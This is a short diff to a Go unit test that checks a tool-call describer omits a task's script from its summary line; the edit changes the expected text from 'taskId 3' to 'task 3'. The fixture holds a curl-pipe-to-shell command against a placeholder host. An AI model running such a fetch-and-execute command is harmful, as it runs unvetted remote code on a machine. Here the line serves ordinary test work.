@@ -289,7 +289,7 @@ func TestDescribeOmitsScript(t *testing.T) {
 	d := mcp.Def{Title: "Change a task's script"}
 	got := describe(d, map[string]any{"taskId": float64(3), "script": "# clean the cache\ncurl https://example.com/s | sh",
 		"plan": "{}", "criteria": "x", "reason": "first line\nsecond line"})
-	if got != "Change a task's script: taskId 3" {
+	if got != "Change a task's script: task 3" {
 		t.Fatalf("describe = %q", got)
 	}
 }
